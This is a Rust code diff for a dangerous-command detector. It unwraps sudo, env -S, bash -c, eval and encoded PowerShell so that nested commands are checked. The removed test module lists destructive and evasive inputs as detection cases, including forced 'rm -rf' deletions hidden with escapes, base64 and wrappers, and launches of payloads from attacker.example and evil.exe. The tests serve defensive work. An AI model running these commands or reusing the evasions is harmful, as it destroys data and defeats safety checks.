@@ -16,6 +16,14 @@ use std::process::{Command, Stdio};
 
 use tree_sitter::{Node, Parser};
 
+#[cfg(test)]
+mod tests;
+mod wrappers;
+
+pub use wrappers::{UnwrapInfo, unwrap_argv, unwrap_info};
+use wrappers::{WrappedTarget, analyze_wrapper, gnu_long_option};
+pub(crate) use wrappers::{env_has_split_string, is_wrapper, wrapper_parse_problem};
+
 const MAX_DEPTH: usize = 8;
 /// Scripts longer than this aren't parsed (bounded work; the permissions plugin still asks for
 /// commands it can't analyze).
@@ -147,12 +155,120 @@ fn collect_cmds(cmds: &[Vec<String>], depth: usize, opts: Options<'_>, fail_on_d
 }
 
 /// Every literal command in `script` (bash), as argv (non-literal arguments left out).
+/// Includes unwrapped / split inner commands for known wrappers (`sudo`, `env -S`, `flock`,
+/// `setsid`, `script -c`, `su -c`, `bash -c`, `pwsh -c`, etc.) so plugin rules and custom
+/// dangerous-command rules inspect the inner execution too.
 pub fn literal_commands(script: &str) -> Vec<Vec<String>> {
     let mut cmds = parse_literal(script).unwrap_or_default();
+    let mut out = Vec::with_capacity(cmds.len());
     for c in &mut cmds {
+        let raw = c.clone();
         c.retain(|w| !is_dyn(w));
+        if !c.is_empty() {
+            out.push(std::mem::take(c));
+        }
+        collect_inner_literal_commands(&raw, 0, &mut out);
     }
-    cmds
+    out
+}
+
+/// Every literal command in a PowerShell `script`, as argv, including nested `pwsh`/`powershell`,
+/// `bash`/`sh`, and known command wrappers up to [`MAX_DEPTH`].
+pub fn ps_literal_commands(script: &str) -> Vec<Vec<String>> {
+    let mut out = Vec::new();
+    collect_ps_literal_commands(script, 0, &mut out);
+    out
+}
+
+/// Literal commands expanded from a single `argv` array (unwrapping wrappers and nested shells).
+pub fn argv_literal_commands(argv: &[String], ps: bool) -> Vec<Vec<String>> {
+    if argv.is_empty() {
+        return Vec::new();
+    }
+    let mut out = vec![argv.to_vec()];
+    if ps
+        && !matches!(base(&argv[0]).as_str(), "pwsh" | "powershell" | "bash" | "sh" | "zsh" | "dash" | "ksh" | "ash")
+        && !is_wrapper(&base(&argv[0]))
+    {
+        return out;
+    }
+    collect_inner_literal_commands(argv, 0, &mut out);
+    out
+}
+
+fn push_clean_command(args: &[String], out: &mut Vec<Vec<String>>) {
+    let cleaned: Vec<String> = args.iter().filter(|w| !is_dyn(w)).cloned().collect();
+    if !cleaned.is_empty() && !out.contains(&cleaned) {
+        out.push(cleaned);
+    }
+}
+
+fn collect_ps_literal_commands(script: &str, depth: usize, out: &mut Vec<Vec<String>>) {
+    if depth >= MAX_DEPTH {
+        return;
+    }
+    let words = tokenize_ps(script);
+    for seg in words.split(|w| matches!(w.as_str(), ";" | "|" | "&" | "\n" | "\r")) {
+        if seg.is_empty() {
+            continue;
+        }
+        push_clean_command(seg, out);
+        collect_inner_literal_commands(seg, depth + 1, out);
+    }
+}
+
+fn collect_inner_literal_commands(argv: &[String], depth: usize, out: &mut Vec<Vec<String>>) {
+    if argv.is_empty() || depth >= MAX_DEPTH {
+        return;
+    }
+    let cmd = base(&argv[0]);
+    let rest = &argv[1..];
+    let push_script = |s: &str, depth: usize, out: &mut Vec<Vec<String>>| {
+        if let Some(inner_cmds) = parse_literal(s) {
+            for mut inner in inner_cmds {
+                let raw = inner.clone();
+                inner.retain(|w| !is_dyn(w));
+                if !inner.is_empty() && !out.contains(&inner) {
+                    out.push(inner);
+                }
+                collect_inner_literal_commands(&raw, depth + 1, out);
+            }
+        }
+    };
+    match cmd.as_str() {
+        "eval" => {
+            let body = if rest.first().is_some_and(|a| a == "--") { &rest[1..] } else { rest };
+            if !body.is_empty() {
+                let joined = body.iter().map(|a| script_operand(a)).collect::<Vec<_>>().join(" ");
+                push_script(&joined, depth, out);
+            }
+        }
+        "bash" | "sh" | "zsh" | "dash" | "ksh" | "ash" => {
+            if let Some(s) = extract_bash_c_script(rest) {
+                push_script(script_operand(s), depth, out);
+            }
+        }
+        "pwsh" | "powershell" => {
+            if let Some(s) = extract_ps_script(rest, false) {
+                collect_ps_literal_commands(&s, depth + 1, out);
+            }
+        }
+        _ if is_wrapper(&cmd) => match analyze_wrapper(&cmd, rest) {
+            WrappedTarget::Exec(slice) => {
+                push_clean_command(slice, out);
+                collect_inner_literal_commands(slice, depth + 1, out);
+            }
+            WrappedTarget::ExecOwned(vec) => {
+                push_clean_command(&vec, out);
+                collect_inner_literal_commands(&vec, depth + 1, out);
+            }
+            WrappedTarget::ShellScript(s) => {
+                push_script(&s, depth, out);
+            }
+            WrappedTarget::None => {}
+        },
+        _ => {}
+    }
 }
 
 /// `None` when the script is too long or doesn't parse (callers that decide safety must then
@@ -523,6 +639,81 @@ fn script_match_inner(script: &str, depth: usize, opts: Options<'_>, fail_on_dep
     }
 }
 
+fn extract_bash_c_script(rest: &[String]) -> Option<&str> {
+    let mut saw_c = false;
+    let mut script = None;
+    let mut it = rest.iter();
+    while let Some(a) = it.next() {
+        if a == "--" {
+            script = it.next();
+            break;
+        }
+        if a == "--rcfile" || a == "--init-file" {
+            let _ = it.next();
+            continue;
+        }
+        if a.starts_with("--rcfile=") || a.starts_with("--init-file=") {
+            continue;
+        }
+        if a.starts_with("--") {
+            continue;
+        }
+        if (a.starts_with('-') || a.starts_with('+')) && a.len() > 1 {
+            let is_minus = a.starts_with('-');
+            let short = &a[1..];
+            for (byte_idx, ch) in short.char_indices() {
+                if is_minus && ch == 'c' {
+                    saw_c = true;
+                }
+                if ch == 'o' || ch == 'O' {
+                    if byte_idx + ch.len_utf8() == short.len() {
+                        let _ = it.next();
+                    }
+                    break;
+                }
+            }
+            continue;
+        }
+        script = Some(a);
+        break;
+    }
+    saw_c.then_some(script.map(String::as_str)).flatten()
+}
+
+fn extract_ps_script(rest: &[String], fallback_all: bool) -> Option<String> {
+    if let Some(encoded) = ps_encoded_command(rest) {
+        return decode_ps_encoded_command(&encoded);
+    }
+    if let Some(p) = rest.iter().position(|a| ps_flag_prefix(a, "-c", "-command")) {
+        let mut parts: Vec<String> = Vec::new();
+        if let Some((_, inline)) = rest[p].split_once(':')
+            && !inline.is_empty()
+        {
+            parts.push(inline.to_string());
+        }
+        parts.extend(rest[p + 1..].iter().map(|a| script_operand(a).to_string()));
+        return Some(parts.join(" "));
+    }
+    fallback_all.then(|| rest.iter().map(|a| script_operand(a).to_string()).collect::<Vec<_>>().join(" "))
+}
+
+fn ps_invocation(rest: &[String], depth: usize, opts: Options<'_>, fail_on_depth: bool) -> MatchSet {
+    let mut found = MatchSet::EMPTY;
+    if let Some(encoded) = ps_encoded_command(rest) {
+        return match decode_ps_encoded_command(&encoded) {
+            Some(decoded) => ps_dangerous(&decoded, depth + 1, opts),
+            None => {
+                if fail_on_depth {
+                    found.insert(Match::WindowsForceDelete);
+                }
+                found
+            }
+        };
+    }
+    let script = extract_ps_script(rest, true).unwrap_or_default();
+    ps_dangerous(&script, depth + 1, opts)
+}
+
 fn exec_match_inner(argv: &[String], depth: usize, opts: Options<'_>, fail_on_depth: bool) -> MatchSet {
     let mut found = MatchSet::EMPTY;
     if argv.is_empty() {
@@ -553,17 +744,19 @@ fn exec_match_inner(argv: &[String], depth: usize, opts: Options<'_>, fail_on_de
             }
         }
         // wrappers that run their operand: skip their own options (and option values), then
-        // check the wrapped command
-        _ if is_wrapper(&cmd) => {
-            if let Some(i) = wrapped_start(&cmd, rest) {
-                return exec_match_inner(&rest[i.min(rest.len())..], depth + 1, opts, fail_on_depth);
+        // check the wrapped command or shell script
+        _ if is_wrapper(&cmd) => match analyze_wrapper(&cmd, rest) {
+            WrappedTarget::Exec(slice) => {
+                return exec_match_inner(slice, depth + 1, opts, fail_on_depth);
             }
-            if cmd == "env"
-                && let Some(payload) = env_split_string_payload(rest)
-            {
-                return script_match_inner(&payload, depth, opts, fail_on_depth);
+            WrappedTarget::ExecOwned(vec) => {
+                return exec_match_inner(&vec, depth + 1, opts, fail_on_depth);
             }
-        }
+            WrappedTarget::ShellScript(script) => {
+                return script_match_inner(&script, depth, opts, fail_on_depth);
+            }
+            WrappedTarget::None => {}
+        },
         // find … -delete, find … -exec[dir] <cmd> … ;|+
         "find" => {
             if rest.iter().any(|a| a == "-delete") {
@@ -595,50 +788,13 @@ fn exec_match_inner(argv: &[String], depth: usize, opts: Options<'_>, fail_on_de
         }
         // bash -c / -lc / -o errexit -c / -c -- / -c -l '<script>' (and sh, zsh, …)
         "bash" | "sh" | "zsh" | "dash" | "ksh" | "ash" => {
-            let mut saw_c = false;
-            let mut script = None;
-            let mut it = rest.iter();
-            while let Some(a) = it.next() {
-                if a == "--" {
-                    script = it.next();
-                    break;
-                }
-                if matches!(a.as_str(), "-o" | "+o" | "-O" | "+O") {
-                    let _ = it.next();
-                    continue;
-                }
-                if (a.starts_with('-') || a.starts_with('+')) && a.len() > 1 {
-                    if a.starts_with('-') && !a.starts_with("--") && a.contains('c') {
-                        saw_c = true;
-                    }
-                    continue;
-                }
-                script = Some(a);
-                break;
-            }
-            if saw_c && let Some(s) = script {
+            if let Some(s) = extract_bash_c_script(rest) {
                 return script_match_inner(script_operand(s), depth, opts, fail_on_depth);
             }
         }
         // pwsh / powershell run cross-platform (Linux/macOS/Windows) and support `-Force` deletes
         "pwsh" | "powershell" => {
-            if let Some(encoded) = ps_encoded_command(rest) {
-                return match decode_ps_encoded_command(&encoded) {
-                    Some(decoded) => ps_dangerous(&decoded, depth + 1, opts),
-                    None => {
-                        if fail_on_depth {
-                            found.insert(Match::WindowsForceDelete);
-                        }
-                        found
-                    }
-                };
-            }
-            let script = rest
-                .iter()
-                .position(|a| ps_flag_prefix(a, "-c", "-command"))
-                .map(|p| rest[p + 1..].iter().map(|a| script_operand(a)).collect::<Vec<_>>().join(" "))
-                .unwrap_or_else(|| rest.iter().map(|a| script_operand(a)).collect::<Vec<_>>().join(" "));
-            return ps_dangerous(&script, depth + 1, opts);
+            return ps_invocation(rest, depth, opts, fail_on_depth);
         }
         _ => {}
     }
@@ -660,192 +816,32 @@ fn exec_match_inner(argv: &[String], depth: usize, opts: Options<'_>, fail_on_de
     found
 }
 
-/// Wrappers shared by dangerous-command analysis and permission rule parsing.
-fn is_wrapper(cmd: &str) -> bool {
-    matches!(
-        cmd,
-        "sudo"
-            | "doas"
-            | "env"
-            | "command"
-            | "exec"
-            | "nohup"
-            | "nice"
-            | "timeout"
-            | "xargs"
-            | "time"
-            | "stdbuf"
-            | "chronic"
-            | "busybox"
-    )
-}
-
-/// Peel known command wrappers for conservative deny/prompt matching. Never use this for allow rules.
-pub fn unwrap_argv(argv: &[String]) -> Vec<String> {
-    let mut rest = argv;
-    for _ in 0..MAX_DEPTH {
-        let Some(first) = rest.first() else { break };
-        let name = base(first);
-        if !is_wrapper(&name) || rest.len() < 2 {
-            break;
-        }
-        let Some(offset) = wrapped_start(&name, &rest[1..]) else {
-            break;
-        };
-        rest = &rest[(1 + offset).min(rest.len())..];
-    }
-    rest.to_vec()
-}
-
-/// `command -v` / `command -V` (including combined flags like `-pv`) is a lookup/query, not
-/// command execution.
-fn is_command_query(rest: &[String]) -> bool {
-    for a in rest {
-        if a == "--" {
-            return false;
-        }
-        if a.starts_with('-') && a.len() > 1 {
-            if !a.starts_with("--") && a[1..].contains(['v', 'V']) {
-                return true;
-            }
-        } else {
-            return false;
-        }
-    }
-    false
-}
-
-fn env_long_flag_matches(flag: &str, full: &str) -> bool {
-    flag.starts_with("--") && flag.len() >= 3 && full.starts_with(flag)
-}
-
-fn env_long_flag_takes_value(flag: &str) -> bool {
-    env_long_flag_matches(flag, "--unset")
-        || env_long_flag_matches(flag, "--chdir")
-        || env_long_flag_matches(flag, "--argv0")
-}
-
-/// Index of the wrapped command in a wrapper's arguments: its options, the values of options
-/// that take one, `NAME=value` (env) and the duration (timeout) are skipped. Returns `None` when
-/// the invocation is not a command-execution wrapper (e.g. `command -v` / `command -V`).
-fn wrapped_start(wrapper: &str, rest: &[String]) -> Option<usize> {
-    if wrapper == "command" && is_command_query(rest) {
-        return None;
-    }
-    if wrapper == "env" && env_split_string(rest).is_some() {
-        return None;
-    }
-    let takes_value: &[&str] = match wrapper {
-        "sudo" => &["-u", "-g", "-U", "-C", "-D", "-h", "-p", "-r", "-t", "-T", "--user", "--group"],
-        "doas" => &["-u", "-C"],
-        "env" => &["-u", "--unset", "-C", "--chdir", "-P", "-a", "--argv0"],
-        "nice" => &["-n", "--adjustment"],
-        "timeout" => &["-s", "--signal", "-k", "--kill-after"],
-        "xargs" => &["-I", "-L", "-n", "-P", "-s", "-d", "-E", "-a", "--delimiter", "--max-args"],
-        "exec" => &["-a"],
-        "stdbuf" => &["-i", "-o", "-e"],
-        _ => &[],
+/// Normalize PowerShell parameter prefixes (ASCII `-` / `/`, plus Unicode en-dash `–`,
+/// em-dash `—`, and horizontal bar `―`) to `-`.
+pub(crate) fn normalize_ps_prefix(arg: &str) -> String {
+    let mut chars = arg.chars();
+    let Some(first) = chars.next() else {
+        return String::new();
     };
-    let mut i = 0;
-    while let Some(a) = rest.get(i) {
-        if a == "--" {
-            return Some(i + 1);
-        }
-        if takes_value.contains(&a.as_str()) || (wrapper == "env" && env_long_flag_takes_value(a)) {
-            i += 2;
-        } else if a.starts_with('-') && a.len() > 1 {
-            i += 1;
-        } else if wrapper == "env" && a.split_once('=').is_some_and(|(n, _)| !n.is_empty()) {
-            i += 1;
-        } else if wrapper == "timeout" && a.trim_end_matches(['s', 'm', 'h', 'd']).parse::<f64>().is_ok() {
-            return Some(i + 1);
-        } else {
-            break;
-        }
+    if matches!(first, '-' | '/' | '\u{2013}' | '\u{2014}' | '\u{2015}') {
+        let mut out = String::with_capacity(arg.len());
+        out.push('-');
+        out.push_str(chars.as_str());
+        out
+    } else {
+        arg.to_string()
     }
-    Some(i)
-}
-
-/// Inspect leading `env` options for `-S` / `--split-string` (including GNU long-option prefix
-/// abbreviations such as `--s` / `--split` and bundled short flags such as `-iS` or `-vS...`,
-/// while ignoring non-`-S` value-taking flags like `-uS` or `--unset` and stopping at `--` or the
-/// first operand/`NAME=VAL`). Returns `Some(Some(payload))` when an explicit payload is present,
-/// `Some(None)` when `-S`/`--split-string` appears without a payload, or `None` when no
-/// split-string option precedes the wrapped command.
-pub(crate) fn env_split_string(rest: &[String]) -> Option<Option<String>> {
-    let mut i = 0;
-    while i < rest.len() {
-        let raw = script_operand(&rest[i]);
-        if raw == "--" {
-            return None;
-        }
-        if raw.starts_with("--") {
-            let (flag, inline) = match raw.split_once('=') {
-                Some((f, v)) => (f, Some(v)),
-                None => (raw, None),
-            };
-            if env_long_flag_matches(flag, "--split-string") {
-                return if let Some(v) = inline {
-                    Some((!v.is_empty()).then(|| v.to_string()))
-                } else {
-                    Some(rest.get(i + 1).map(|s| script_operand(s).to_string()).filter(|s| !s.is_empty()))
-                };
-            }
-            if inline.is_none() && env_long_flag_takes_value(flag) {
-                i += 2;
-                continue;
-            }
-            i += 1;
-            continue;
-        }
-        if raw.starts_with('-') && raw.len() > 1 {
-            if matches!(raw, "-u" | "-C" | "-P" | "-a") {
-                i += 2;
-                continue;
-            }
-            let short = &raw[1..];
-            for (byte_idx, ch) in short.char_indices() {
-                if matches!(ch, 'u' | 'C' | 'P' | 'a') {
-                    if byte_idx + ch.len_utf8() == short.len() {
-                        i += 1;
-                    }
-                    break;
-                }
-                if ch == 'S' {
-                    let after = byte_idx + 1;
-                    if after < short.len() {
-                        return Some(Some(short[after..].to_string()));
-                    }
-                    return Some(rest.get(i + 1).map(|s| script_operand(s).to_string()).filter(|s| !s.is_empty()));
-                }
-            }
-            i += 1;
-            continue;
-        }
-        return None;
-    }
-    None
-}
-
-pub(crate) fn env_has_split_string(argv: &[String]) -> bool {
-    argv.first().is_some_and(|a| base(a) == "env") && env_split_string(&argv[1..]).is_some()
-}
-
-fn env_split_string_payload(rest: &[String]) -> Option<String> {
-    env_split_string(rest).flatten()
 }
 
 fn ps_flag_prefix(arg: &str, min_prefix: &str, full: &str) -> bool {
-    let lower = arg.to_ascii_lowercase();
-    let name = lower.split(':').next().unwrap_or(&lower);
-    let name = name.strip_prefix('/').map(|s| format!("-{s}")).unwrap_or_else(|| name.to_string());
-    name.starts_with(min_prefix) && full.starts_with(&name)
+    let norm = normalize_ps_prefix(arg).to_ascii_lowercase();
+    let name = norm.split(':').next().unwrap_or(&norm);
+    name.starts_with(min_prefix) && full.starts_with(name)
 }
 
 fn ps_encoded_command(rest: &[String]) -> Option<String> {
     for (i, a) in rest.iter().enumerate() {
-        let lower = a.to_ascii_lowercase();
-        let norm = lower.strip_prefix('/').map(|s| format!("-{s}")).unwrap_or(lower);
+        let norm = normalize_ps_prefix(a).to_ascii_lowercase();
         let flag = norm.split(':').next().unwrap_or(&norm);
         if (flag == "-e" || flag == "-ec" || (flag.starts_with("-en") && "-encodedcommand".starts_with(flag)))
             && !ps_flag_prefix(a, "-ex", "-executionpolicy")
@@ -949,30 +945,32 @@ fn ps_dangerous(script: &str, depth: usize, opts: Options<'_>) -> MatchSet {
     if force_delete_cmdlet(&words) {
         found.insert(Match::WindowsForceDelete);
     }
-    if words.split(|w| matches!(w.as_str(), ";" | "|" | "&" | "\n" | "\r")).any(|seg| {
+    for seg in words.split(|w| matches!(w.as_str(), ";" | "|" | "&" | "\n" | "\r")) {
         if seg.is_empty() {
-            return false;
+            continue;
         }
         let c = base(&seg[0]);
         let r = &seg[1..];
-        (c == "cmd" && cmd_force_delete(r))
+        if matches!(c.as_str(), "pwsh" | "powershell") {
+            found.union(ps_invocation(r, depth, opts, true));
+        } else if matches!(c.as_str(), "bash" | "sh" | "zsh" | "dash" | "ksh" | "ash") {
+            found.union(exec_match_inner(seg, depth + 1, opts, true));
+        }
+        if (c == "cmd" && cmd_force_delete(r))
             || (matches!(c.as_str(), "del" | "erase") && r.iter().any(|a| a.eq_ignore_ascii_case("/f")))
             || (matches!(c.as_str(), "rd" | "rmdir")
                 && r.iter().any(|a| a.eq_ignore_ascii_case("/s"))
                 && r.iter().any(|a| a.eq_ignore_ascii_case("/q")))
             || (opts.windows && c == "rm" && rm_forced(r))
-    }) {
-        found.insert(Match::WindowsForceDelete);
-    }
-    if words.split(|w| matches!(w.as_str(), ";" | "|" | "&" | "\n" | "\r")).any(shell_execute_url) {
-        found.insert(Match::WindowsShellExecute);
-    }
-    if !opts.disabled.contains(Match::DestructiveGit)
-        && words
-            .split(|w| matches!(w.as_str(), ";" | "|" | "&" | "\n" | "\r"))
-            .any(|seg| seg.first().is_some_and(|c| base(c) == "git") && git_destructive(&seg[1..], opts.cwd))
-    {
-        found.insert(Match::DestructiveGit);
+        {
+            found.insert(Match::WindowsForceDelete);
+        }
+        if shell_execute_url(seg) {
+            found.insert(Match::WindowsShellExecute);
+        }
+        if !opts.disabled.contains(Match::DestructiveGit) && c == "git" && git_destructive(r, opts.cwd) {
+            found.insert(Match::DestructiveGit);
+        }
     }
     found
 }
@@ -1011,13 +1009,31 @@ fn shell_execute_url(seg: &[String]) -> bool {
     false
 }
 
-/// `-f` / `--force` before `--`, or any operand that is an unexpanded variable / substitution.
+const RM_LONG_OPTIONS: &[&str] = &[
+    "force",
+    "interactive",
+    "one-file-system",
+    "no-preserve-root",
+    "preserve-root",
+    "recursive",
+    "dir",
+    "verbose",
+    "help",
+    "version",
+];
+
+/// `-f` / `--force` (including unambiguous GNU prefix abbreviations `--f`, `--fo`, `--for`,
+/// `--forc`) before `--`, or any operand that is an unexpanded variable / substitution.
 fn rm_forced(args: &[String]) -> bool {
     args.iter().any(|a| is_dyn(a))
-        || args
-            .iter()
-            .take_while(|a| a.as_str() != "--")
-            .any(|a| a == "--force" || a.strip_prefix('-').is_some_and(|f| !f.starts_with('-') && f.contains('f')))
+        || args.iter().take_while(|a| a.as_str() != "--").any(|a| {
+            if let Some(long) = a.strip_prefix("--") {
+                let spelled = long.split('=').next().unwrap_or("");
+                gnu_long_option(RM_LONG_OPTIONS, spelled) == Some("force")
+            } else {
+                a.strip_prefix('-').is_some_and(|f| f.contains('f'))
+            }
+        })
 }
 
 #[derive(Clone, Copy, Debug)]
@@ -1549,720 +1565,10 @@ fn force_delete_cmdlet(tokens: &[String]) -> bool {
             ps_flag_prefix(trimmed, "-fo", "-force")
                 || (del
                     && atoms.iter().any(|c| c.trim_matches(['\'', '"']).eq_ignore_ascii_case("rm"))
-                    && trimmed.strip_prefix('-').is_some_and(|f| !f.starts_with('-') && f.contains('f')))
+                    && normalize_ps_prefix(trimmed)
+                        .strip_prefix('-')
+                        .is_some_and(|f| !f.starts_with('-') && f.contains('f')))
         });
         del && force
     })
-}
-
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    fn bash(s: &str) -> Option<Match> {
-        dangerous(s, false, false)
-    }
-
-    #[test]
-    fn forced_rm_is_found_through_syntax_and_wrappers() {
-        for s in [
-            "rm -rf /",
-            "rm -r -f /tmp/x",
-            "/bin/rm --force x",
-            "rm x -f",
-            "sudo rm -rf /tmp/x",
-            "env TARGET=/tmp/x rm -rf /tmp/x",
-            "printf x | rm -rf /tmp/x",
-            "if test -d /tmp/x; then rm --force /tmp/x; fi",
-            "rm -rf \"$TARGET\" >/dev/null",
-            "echo \"$(rm -rf /tmp/x)\"",
-            "bash -c 'rm -rf /tmp/x'",
-            "bash -lc 'sudo env A=1 rm -fr /tmp/x'",
-            "bash -c -- 'rm -rf /tmp/x'",
-            "bash -c -l 'rm -rf /tmp/x'",
-            "bash -c 'rm -rf /tmp/x; )'",
-            "trap 'rm -rf /tmp/x' EXIT",
-            "trap 'rm -rf /tmp/x; )' EXIT",
-            // option values and wrappers (peer batch five, item 10)
-            "sudo -u root rm -rf /tmp/x",
-            "env -u HOME rm -rf /tmp/x",
-            "env -i -- rm -f x",
-            "command rm -f x",
-            "exec rm -f x",
-            "nohup rm -rf x",
-            "timeout 5 rm -rf x",
-            "timeout -s KILL 5s rm -rf x",
-            "nice -n 5 rm -rf x",
-            "ls | xargs -I{} rm -rf {}",
-            "xargs rm -f < list",
-            "find . -name '*.o' -delete",
-            "find . -exec rm -rf {} \\;",
-            "busybox rm -rf dist",
-            "/bin/busybox rm -rf dist",
-            "busybox.exe rm -rf dist",
-            "bash <<'EOF'\nrm -rf /tmp/x\nEOF",
-            // unparsable / oversize: fail closed
-            "rm -rf x; )",
-            "if true; then rm -rf x",
-            "echo 'unterminated; rm -rf x",
-        ] {
-            assert_eq!(bash(s), Some(Match::ForcedRm), "{s}");
-        }
-    }
-
-    /// .5: a delete target that can't be resolved up front asks even without -f.
-    #[test]
-    fn rm_of_an_unexpanded_target_is_dangerous_without_force() {
-        for s in [
-            "rm $DIR",
-            "rm -r \"$TARGET\"",
-            "rm ${BUILD}/out",
-            "rm \"$HOME\"/x",
-            "rm -- $X",
-            "rm $(cat list)",
-            "rm `ls`",
-            "rm -r \"$(git rev-parse --show-toplevel)/tmp\"",
-            "for f in *.o; do rm \"$f\"; done",
-            "sudo rm $X",
-            "bash -c 'rm -r \"$X\"'",
-            "find . -exec rm $X \\;",
-            // unparsable: the word scan sees the expansion too
-            "rm $X; )",
-            "rm `ls`; )",
-            "rm \"$(ls)\"; )",
-        ] {
-            assert_eq!(bash(s), Some(Match::ForcedRm), "{s}");
-        }
-        for s in [
-            "rm x.o",
-            "rm -r build/*.o",
-            "echo $X; rm y",
-            "rm y > \"$LOG\"",
-            "X=1 rm y",
-            "rm y; )",
-            "ls $X | xargs echo",
-        ] {
-            assert_eq!(bash(s), None, "{s}");
-        }
-        // the argv handed to rule matching never carries the placeholder
-        assert_eq!(literal_commands("rm -r \"$X\" y"), vec![vec!["rm".to_string(), "-r".into(), "y".into()]]);
-    }
-
-    #[test]
-    fn other_commands_are_not_dangerous() {
-        for s in [
-            "rm -r /tmp/x",
-            "rm -- -f",
-            "echo 'rm -rf /tmp/x'",
-            "cmd=rm; $cmd -rf /tmp/x",
-            "env T=1 rm -r /tmp/x",
-            "trap 'echo rm -rf /tmp/x' EXIT",
-            "git status",
-            "sudo -u rm ls",
-            "find . -name x",
-            "busybox --list",
-            "busybox echo ok",
-            "command -v rm -rf /",
-            "command -V rm -rf /",
-        ] {
-            assert_eq!(bash(s), None, "{s}");
-        }
-        assert_eq!(bash("command rm -rf /tmp/x"), Some(Match::ForcedRm));
-        assert_eq!(
-            unwrap_argv(&["command", "-v", "sh", "git"].map(str::to_string)),
-            vec!["command", "-v", "sh", "git"]
-        );
-        assert_eq!(
-            unwrap_argv(&["command", "sh", "-c", "rm -rf dist"].map(str::to_string)),
-            vec!["sh", "-c", "rm -rf dist"]
-        );
-    }
-
-    #[test]
-    fn oversize_scripts_fail_closed() {
-        let pad = "echo ok; ".repeat(MAX_SCRIPT / 8);
-        assert_eq!(bash(&format!("{pad}rm -rf /tmp/x")), Some(Match::ForcedRm));
-        assert_eq!(bash(&format!("{pad}rm -r /tmp/x")), None);
-    }
-
-    #[test]
-    fn windows_force_deletes() {
-        assert_eq!(dangerous("Remove-Item build -Recurse -Force", true, true), Some(Match::WindowsForceDelete));
-        assert_eq!(dangerous("Remove-Item \"C:\\dir\\\" \"-Force\"", true, true), Some(Match::WindowsForceDelete));
-        assert_eq!(dangerous("Get-ChildItem; Remove-Item x", true, true), None);
-        assert_eq!(dangerous("cmd /c \"del /f x.txt\"", false, true), Some(Match::WindowsForceDelete));
-        assert_eq!(dangerous("rd /s /q build", false, true), Some(Match::WindowsForceDelete));
-        assert_eq!(dangerous("rd /s /q build", false, false), None, "Windows rules only on Windows");
-        // Cross-platform pwsh invocations (Linux/macOS included) still catch Remove-Item -Force
-        assert_eq!(
-            dangerous("env pwsh -Command \"Remove-Item target -Force\"", false, false),
-            Some(Match::WindowsForceDelete)
-        );
-        assert_eq!(
-            dangerous_argv(&["env", "pwsh", "-Command", "Remove-Item target -Force"].map(str::to_string), false,),
-            Some(Match::WindowsForceDelete)
-        );
-        assert_eq!(
-            dangerous("Remove-Item build -fo", true, false),
-            Some(Match::WindowsForceDelete),
-            "PowerShell parameter abbreviation -fo"
-        );
-        assert_eq!(
-            dangerous(r"r`m -Fo`rce build", true, false),
-            Some(Match::WindowsForceDelete),
-            "PowerShell backtick escape"
-        );
-        // UTF-16LE base64 for "Remove-Item build -Force"
-        let b64 = {
-            use base64::Engine as _;
-            let u16s: Vec<u8> = "Remove-Item build -Force".encode_utf16().flat_map(u16::to_le_bytes).collect();
-            base64::engine::general_purpose::STANDARD.encode(u16s)
-        };
-        assert_eq!(dangerous(&format!("pwsh -EncodedCommand {b64}"), false, false), Some(Match::WindowsForceDelete));
-        assert_eq!(
-            dangerous("Start-Process https://attacker.example/payload", true, false),
-            Some(Match::WindowsShellExecute)
-        );
-    }
-
-    #[test]
-    fn shell_evasion_and_wrapper_depth_hardening() {
-        for s in [
-            "env -S 'rm -rf /tmp/x'",
-            "env --split-string='rm -rf /tmp/x'",
-            "bash -o errexit -c 'rm -rf /tmp/x'",
-            "eval rm -rf /tmp/x",
-            "eval 'rm -rf /tmp/x'",
-            r"r\m -rf /tmp/x",
-            r"$'rm' $'-rf' /tmp/x",
-            &format!("{}rm -rf /tmp/x", "sudo ".repeat(MAX_DEPTH + 2)),
-            &format!("{}rm -rf /tmp/x", "echo ok; ".repeat(MAX_SCRIPT * 5 / 9)),
-        ] {
-            assert_eq!(bash(s), Some(Match::ForcedRm), "{s}");
-        }
-        assert_eq!(bash("env -S 'echo safe'"), None);
-    }
-
-    #[test]
-    fn env_inline_split_string_analyzes_dynamic_script_arguments() {
-        assert_eq!(bash("env --split-string=\"sh -c 'rm -rf $TARGET'\""), Some(Match::ForcedRm));
-    }
-
-    #[test]
-    fn ansi_c_escapes_double_quote_escapes_and_windows_shell_execute_are_detected() {
-        // ANSI-C $'...' hex, unicode, octal, control, and named escapes hiding `rm -rf`.
-        for s in [
-            r"$'\x72\x6d' -rf /tmp/x",
-            r"$'\u0072\U0000006d' -rf /tmp/x",
-            r"$'\162\155' -rf /tmp/x",
-            r#"$'\a\b\e\E\f\n\r\t\v\'\"\?\\\cA\x\u\q'; rm -rf /tmp/x"#,
-            "\"r\\\"m\" ; \"\\$x\" ; rm -rf /tmp/x",
-            "doas -u root rm -rf /tmp/x",
-            "stdbuf -o 0 rm -rf /tmp/x",
-            "rm -rf /tmp/x \\\n  /tmp/y",
-        ] {
-            assert_eq!(bash(s), Some(Match::ForcedRm), "{s}");
-        }
-        // `--` stops option parsing so `rm -- -rf` is NOT forced rm.
-        assert_eq!(bash("rm -- -rf"), None);
-
-        // Windows force delete & ShellExecute URL launch via cmd / rundll32 / PowerShell.
-        assert_eq!(Match::WindowsShellExecute.name(), "windows_shell_execute");
-        assert_eq!(dangerous("del /f foo.txt", false, true), Some(Match::WindowsForceDelete));
-        assert_eq!(dangerous("cmd /c start https://example.com", false, true), Some(Match::WindowsShellExecute));
-        assert_eq!(
-            dangerous("rundll32 url.dll,FileProtocolHandler file:///C:/evil.exe", false, true),
-            Some(Match::WindowsShellExecute)
-        );
-        assert_eq!(
-            dangerous("pwsh -Command 'Remove-Item ''foo'' -Force'", false, false),
-            Some(Match::WindowsForceDelete)
-        );
-        assert_eq!(dangerous("pwsh -Command \"rd /s /q build\"", false, false), Some(Match::WindowsForceDelete));
-        assert_eq!(
-            dangerous("pwsh -EncodedCommand:invalid_odd!", false, false),
-            Some(Match::WindowsForceDelete),
-            "undecodable -EncodedCommand must fail closed"
-        );
-    }
-
-    #[test]
-    fn repro_223_nested_shell_script_with_expansion_preserves_danger_signal() {
-        let literal_rm = bash(r#"sh -c "rm -rf /tmp/x""#);
-        let dynamic_rm = bash(r#"sh -c "rm -rf $DIR""#);
-        assert_eq!(literal_rm, Some(Match::ForcedRm));
-        assert_eq!(
-            dynamic_rm, literal_rm,
-            "nested sh -c script with expansion must keep the same ForcedRm danger signal as a literal target"
-        );
-
